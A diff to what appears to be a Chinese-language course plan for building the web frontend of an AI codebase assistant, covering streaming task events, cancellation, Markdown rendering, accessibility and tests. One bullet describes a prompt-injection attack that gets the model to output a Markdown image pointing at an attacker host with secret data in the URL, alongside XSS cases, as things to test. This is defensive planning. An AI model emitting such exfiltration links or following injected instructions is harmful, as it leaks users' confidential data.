@@ -3089,6 +3089,58 @@ tool prompting（从第 2 周分流过来）放在 §2 和 §5：除了"选对�
 - [ ]  报告视图能展示每条结论的证据和可信程度
 - [ ]  能在 UI 中查看执行过程，并完成一次人工审批
 
+#### 开课复审（2026-12-15）
+
+**前提变了：后端不是"聊天接口"，是第 17 周的任务服务。** 一个问题 = 一个后台任务（202 + SSE 事件流 + `/cancel` + `/decision`），事件有
+status / model_start / tool_start / step / token / failure / end 等多种，不是一串文字。所以原大纲里按"聊天 + 打字机"设计的练习要改成
+"任务界面"：消息列表变成任务时间线，Stop 不只是断开连接，Regenerate / Edit 是提交新任务。
+
+**环境（开课前核实）：**
+- Node 22.22.2；默认 npm 源（proj-eds-npm-local）里没有 react / next。公司 Artifactory 的 `npm-remote` 是 npmjs 的代理，版本和公网一致，
+  **前端依赖都从它装**（`--registry .../api/npm/npm-remote/`，写进 `apps/web/.npmrc`，不改全局配置），固定版本
+- 可用版本：next 16.5.1、react 19.3.1、TypeScript 7.0.2、tailwindcss 4.3.5、react-markdown 10.1.0、streamdown 2.8.3、shiki 4.6.1、
+  vitest 5.1.2、@playwright/test 1.66.0、@axe-core/playwright 4.14.1、openapi-typescript 7.13.0、ai（Vercel AI SDK）7.1.5
+- 本机缓存了 Playwright 的 chromium-1223；装好后核对它对应哪个 Playwright 版本，对不上时用 executablePath 指过去，不从外网下载浏览器
+
+**对技术点的调整（2025-2026 实践）：**
+- **API key 不进浏览器**：用 BFF（Backend for Frontend：Next.js 服务端持有 key，浏览器只和同源的 Next 通信）。第 17 周的 stream-token
+  （浏览器直连后端时给 EventSource 用）作为对照方案实测一次，比较两者的连接数、重连、安全边界
+- **事件流用 reducer 管状态**：任务状态机（pending → running → awaiting_input → succeeded / failed / cancelled）放在一个纯函数 reducer 里，
+  可以脱离浏览器单测；token 太密时按帧合并（requestAnimationFrame），量一下逐 token 渲染和合并渲染的差别
+- **断线重连**：Last-Event-ID 续传（第 17 周后端已支持）；浏览器 HTTP/1.1 每个域名最多 6 个连接（INDEX 63 号小记留下的待测项）在 Playwright 里实测
+- **Stop ≠ 断开**：AbortController 只关掉浏览器这一端，后端任务照样跑、照样花 token；Stop 要调 `/cancel`，再等事件流里的状态确认
+- **流式 Markdown**：没闭合的代码块、表格在流式过程中会闪烁和跳动；对比 react-markdown 直接渲染和 streamdown（专为流式设计，
+  会补全没闭合的 Markdown）
+- **渲染模型输出的安全**（承接第 15 周护栏、第 16 周注入评估）：Markdown 里的原始 HTML、`javascript:` 链接，以及**图片外带数据**
+  （注入让模型输出 `![](https://攻击者/?q=机密)`，浏览器一渲染就把数据发出去）都要实测；外部图片默认不加载
+- **Generative UI**（OpenUI 小记）：本产品不让模型生成 UI 描述；后端把回答解析成结构化数据（第 17 周的 EvidenceRow），
+  前端只渲染已知组件（报告表、证据卡、审批卡）——模型输出只是数据，不决定界面
+- **类型契约**：用 openapi-typescript 从 FastAPI 的 OpenAPI 生成 TS 类型，后端改了字段，前端编译就报错
+- **无障碍（accessibility）**：流式区域用 aria-live、键盘能完成全部操作，用 axe 自动检查
+- **测试**：reducer / 组件用 Vitest，端到端用 Playwright 连**真的 uvicorn 子进程**（第 17 周的规则：在真实部署形态里测）；大部分用假模型，
+  最后用 SCNet-Max 跑一次真实任务
+- **不采用 Vercel AI SDK 的 useChat**：它的协议是"聊天消息 + 部件"，本产品的审批、取消、断点续传都在自己的任务事件里，
+  套进去要写一层转换且丢掉这些语义。在笔记里对照它的消息部件（text / reasoning / tool / data）和本产品事件的对应关系
+- **多模态**：本产品是代码库助手，§5 改成"上传 diff / patch 文件做变更影响分析"（文件上传、拖拽、大小和类型校验在前后端各做一次）。
+  图片和语音输入和产品关系不大，记进 `cross_week_deferrals.md`（语音还涉及 Chrome 的 Web Speech API 会把音频发到外部服务）
+- **反馈 👍👎**：存到后端，👎 的任务可以导出成第 14e / 16 周格式的回归用例，把用户反馈接回评估集
+
+**任务文件的形式**：前端代码在 `apps/web/`（Next.js 项目，不能一个任务一个文件），所以每个任务一个说明文件
+`src/week18_frontend/18x_*.md`（中文任务说明 + 检查题），实验驱动脚本仍是 `18x_*.py`，结果写进 notes。
+
+**任务拆分：**
+
+| 任务 | 内容 |
+|---|---|
+| 18-0 | 产品代码抽取：从各周目录**复制**到 `apps/codebase-intel/`（包 `codebase_intel`：domain / agent / runtime / api），只保留产品用到的代码；第 17 周的检查改成 pytest，第 16 周的评估门槛分数不变；补前端要的接口（任务列表、源码片段、反馈、diff 提交） |
+| 18a | Next.js 骨架 + BFF + 类型契约：仓库列表、提交任务、key 不出服务端（检查打包产物和网络请求里没有 key） |
+| 18b | 事件流渲染：reducer 状态机、fetch 流 vs EventSource、按帧合并、Last-Event-ID 重连、6 连接上限、aria-live |
+| 18c | 交互控制：Stop（cancel 与断开的区别）、Regenerate / Edit（新任务 + parent）、任务历史以服务端为准 |
+| 18d | 富文本与安全渲染：Markdown、代码高亮、复制、流式不闪烁；XSS 和图片外带攻击表；证据 `file:line` 点开看源码 |
+| 18e | 北极星报告视图：结论 / 证据 / 可信程度、执行过程时间线、审批卡（批准 / 改参数 / 拒绝、重复点击） |
+| 18f | diff 上传做影响分析 + 👍👎 反馈接回回归用例 |
+| 18g | 端到端：Playwright 连真实服务、axe 无障碍检查、生产构建、SCNet-Max 真实任务验收；周总结 |
+
 #### 本周验收标准
 
 - [ ]  完整的聊天 UI，支持流式渲染
